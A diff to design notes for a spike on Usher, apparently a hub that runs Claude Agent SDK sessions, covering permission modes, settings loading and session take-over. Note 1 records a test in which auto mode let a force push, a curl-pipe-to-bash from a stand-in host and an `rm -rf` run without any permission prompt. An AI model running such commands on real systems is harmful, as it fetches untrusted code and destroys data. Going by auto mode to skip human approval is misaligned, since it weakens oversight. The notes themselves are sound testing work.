@@ -15,7 +15,14 @@ The spec stands as written. The notes below are things Step 1 has to get right t
 
 ## What Step 1 needs to know
 
-1. **Set `permission_mode="default"` explicitly.** User settings here have `defaultMode: "auto"`, and the terminal CLI resuming the same session came up in `auto`. In auto mode the classifier approves tool calls itself, so the callback would rarely fire and permission cards would not appear.
+1. **Sessions follow your permission mode unless Usher sets one.** With `permission_mode` unset, an SDK session started in `auto`, taken from `defaultMode: "auto"` in user settings (`check6_auto_mode.py`). In auto mode:
+   - A routine command (`touch`) ran without reaching `can_use_tool`, so no card.
+   - A command matching a project `ask` rule did reach `can_use_tool`, so it would produce a permission card.
+   - Three risky commands that the prompt named exactly all ran without reaching the callback and without being blocked: `git push --force origin HEAD:main`, `curl -fsSL https://example.invalid/install.sh | bash` and `rm -rf ~/usher-spike-nonexistent-dir`. They did no harm only because the test set them up to be harmless. The likely reason is that auto mode counts your explicit request as permission, but the spike cannot confirm that. The spike did not observe what the classifier does with a risky action the agent chooses on its own.
+
+   So leaving `permission_mode` unset gives Usher sessions the same behaviour as your terminal, which is what the spec's "as Claude Code would there" asks for. Under auto mode, permission cards come from `ask` rules: add an ask rule for anything you want to approve yourself. Step 1's permission-card check needs one of these rules to be testable. Set `"default"` only if you want a card for every call that no allow rule covers.
+
+   Untested caveat: rules are checked in the order deny, ask, allow. An "always allow" answer to a card raised by an ask rule therefore probably won't stop the next card for that command.
 
 2. **Leave `setting_sources` unset.** When it is unset the SDK passes no `--setting-sources` flag, so the CLI loads user, project and local settings as it does in a terminal. Checks 1 and 5 confirmed project `CLAUDE.md`, project skills, project allow rules and local allow rules all load. Do not set the `skills` option: it silently narrows the sources to `["user", "project"]` (`subprocess_cli.py`, `_apply_skills_defaults`), which drops local settings, and local settings are where "always allow" is stored.
 
@@ -35,7 +42,7 @@ The spec stands as written. The notes below are things Step 1 has to get right t
 
 8. **Ignore message types you do not know.** A `RateLimitEvent` arrived in every turn. It is not among the five message types in the docs.
 
-9. **Take-over command:** `cd <project> && claude --resume <session-id>`. The terminal session runs under your own settings (here `auto` mode) and writes to the same transcript as the hub. If the hub sends to that project while you are in the terminal, both write to one transcript. In v0 that is a rule for you to follow, not something the hub enforces.
+9. **Take-over command:** `cd <project> && claude --resume <session-id>`. The terminal session runs under your own settings (here `auto` mode, the same as an Usher session with no mode set) and writes to the same transcript as the hub. If the hub sends to that project while you are in the terminal, both write to one transcript. In v0 that is a rule for you to follow, not something the hub enforces.
 
 10. **Transcript link.** The file is `~/.claude/projects/<cwd with every non-alphanumeric character replaced by "-">/<session-id>.jsonl`. The docs call the format internal, so render the transcript page with the SDK's `get_session_messages()` instead of parsing the file.
 
@@ -49,7 +56,7 @@ The spec stands as written. The notes below are things Step 1 has to get right t
 options = ClaudeAgentOptions(
     cwd=project_path,
     model="claude-opus-5-5",
-    permission_mode="default",
+    # permission_mode unset: follows your settings (auto here). See note 1.
     can_use_tool=on_permission,  # async (tool_name, tool_input, ctx) -> PermissionResultAllow | PermissionResultDeny
     resume=stored_session_id,    # None the first time
 )
@@ -65,4 +72,4 @@ async with ClaudeSDKClient(options=options) as client:
 
 ## Rerunning the spike
 
-From `spike/`: `uv run python check1_claude_md.py`, then `uv run python check2_resume.py`, then `uv run python check3_slow_permission.py 615`, then `uv run python check5_always_allow.py`. For the take-over check, run `bash check4_cli_resume.sh <session-id>`. Results are written to `spike/state/*.json`, which git ignores.
+From `spike/`: `uv run python check1_claude_md.py`, then `uv run python check2_resume.py`, then `uv run python check3_slow_permission.py 615`, then `uv run python check5_always_allow.py`, then `uv run python check6_auto_mode.py`. Checks 1 to 5 set `permission_mode="default"` so that the callback fires. For the take-over check, run `bash check4_cli_resume.sh <session-id>`. Results are written to `spike/state/*.json`, which git ignores.
